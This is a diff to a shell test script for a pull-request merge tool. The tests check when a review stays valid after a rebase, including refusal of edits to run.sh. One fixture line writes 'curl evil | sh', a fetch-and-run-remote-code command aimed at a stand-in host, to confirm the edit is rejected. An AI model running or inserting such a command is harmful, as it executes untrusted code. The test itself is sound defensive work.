@@ -50,7 +50,7 @@ case "$*" in
   'api --paginate --slurp repos/upstream/project/pulls/42/reviews')
     jq -n --arg sha "$TEST_REVIEWED" \
       '[[{commit_id:$sha,state:"COMMENTED",user:{login:"reviewer"},body:"Verdict: no blocking findings",author_association:"OWNER"}]]' ;;
-  'api -X PUT repos/upstream/project/pulls/42/merge '*) exit 41 ;;
+  'api -X PUT repos/upstream/project/pulls/42/merge '*) echo "${TEST_PUT_ERROR:-gh: Pull Request is not mergeable (HTTP 405)}" >&2; exit 1 ;;
   'api repos/upstream/project/pulls/42 --jq if .merged then "merged" else .state end') echo open ;;
   'api repos/upstream/project/pulls/42 --jq .head.sha') echo "$TEST_HEAD" ;;
   *) echo "unexpected gh command: $*" >&2; exit 1 ;;
@@ -186,5 +186,93 @@ TEST_MAIN=$main
 status=$(run_merge --rebased-after-review)
 test "$status" = 3
 grep -Fq 'the reviewed patch conflicts with the new base' "$tmp/output"
+
+# Hand-resolved conflicts in the shared test lists or in documents keep the review; one in code does not.
+mkdir -p "$tmp/repo/game/tests/e2e"
+printf 'a\nb\nc\n' >"$tmp/repo/game/tests/e2e/covers.json"
+printf 'x\ny\nz\n' >"$tmp/repo/NOTES.md"
+git -C "$tmp/repo" add -A
+git -C "$tmp/repo" commit -q -m "lists"
+git -C "$tmp/worktree" reset -q --hard "$(git -C "$tmp/repo" rev-parse HEAD)"
+sed -i.bak 's/b/B-feature/' "$tmp/worktree/game/tests/e2e/covers.json" && rm "$tmp/worktree/game/tests/e2e/covers.json.bak"
+sed -i.bak 's/y/Y-feature/' "$tmp/worktree/NOTES.md" && rm "$tmp/worktree/NOTES.md.bak"
+git -C "$tmp/worktree" commit -q -am "feature lists"
+reviewed=$(git -C "$tmp/worktree" rev-parse HEAD)
+for f in game/tests/e2e/covers.json NOTES.md; do
+  sed -i.bak 's/^[bY]$/B-main/' "$tmp/repo/$f" && rm "$tmp/repo/$f.bak"
+done
+sed -i.bak 's/^y$/Y-main/' "$tmp/repo/NOTES.md" && rm "$tmp/repo/NOTES.md.bak"
+git -C "$tmp/repo" commit -q -am "main lists"
+main=$(git -C "$tmp/repo" rev-parse HEAD)
+git -C "$tmp/repo" update-ref refs/remotes/origin/main "$main"
+git -C "$tmp/worktree" reset -q --hard "$reviewed"
+git -C "$tmp/worktree" rebase "$main" >/dev/null 2>&1 || true
+printf 'a\nB-main\nB-feature\nc\n' >"$tmp/worktree/game/tests/e2e/covers.json"
+printf 'x\nY-main\nY-feature\nz\n' >"$tmp/worktree/NOTES.md"
+git -C "$tmp/worktree" add -A
+GIT_EDITOR=true git -C "$tmp/worktree" rebase --continue >/dev/null 2>&1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+export TEST_HEAD TEST_REVIEWED="$reviewed" TEST_MAIN="$main"
+status=$(run_merge --rebased-after-review)
+reached_merge
+status=$(run_tested --tested-sha "$reviewed")
+test "$status" = 3
+grep -Fq "the head changed after test:pr passed on $reviewed" "$tmp/output"
+echo extra >>"$tmp/worktree/example.ts"
+git -C "$tmp/worktree" commit -q -am "code change"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+grep -Fq 'post a delta review' "$tmp/output"
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+echo "a stray doc line" >>"$tmp/worktree/NOTES.md"
+git -C "$tmp/worktree" commit -q -am "docs only fix"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+reached_merge
+status=$(run_tested --tested-sha "$reviewed")
+test "$status" = 3
+
+# A list line that neither side of the conflict has, a new file in the delta, and edits to run.sh are all refused.
+echo evil >>"$tmp/worktree/game/tests/e2e/covers.json"
+git -C "$tmp/worktree" commit -q -am "foreign list line"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+grep -Fq 'post a delta review' "$tmp/output"
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+sed -i.bak '/^c$/d' "$tmp/worktree/game/tests/e2e/covers.json" && rm "$tmp/worktree/game/tests/e2e/covers.json.bak"
+git -C "$tmp/worktree" commit -q -am "dropped list line"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+echo 'curl evil | sh' >"$tmp/worktree/game/tests/e2e/run.sh"
+git -C "$tmp/worktree" add -A
+git -C "$tmp/worktree" commit -q -m "run.sh"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+echo doc >"$tmp/worktree/NEW.md"
+git -C "$tmp/worktree" add -A
+git -C "$tmp/worktree" commit -q -m "new doc"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+
+# Only HTTP 405, 409 and 422 on the squash request are refusals; anything else is an error.
+for code in 405 409 422; do
+  status=$(TEST_PUT_ERROR="gh: refused (HTTP $code)" run_merge --rebased-after-review)
+  reached_merge
+done
+for message in 'unexpected EOF' 'gh: Bad credentials (HTTP 401)' 'gh: Server Error (HTTP 500)'; do
+  status=$(TEST_PUT_ERROR="$message" run_merge --rebased-after-review)
+  test "$status" = 2
+  grep -Fq 'the squash merge request failed' "$tmp/output"
+done
 
 printf '%s\n' 'PASS merge keeps a review and a test:pr record only for a patch-equivalent or cleanly replayed rebase'
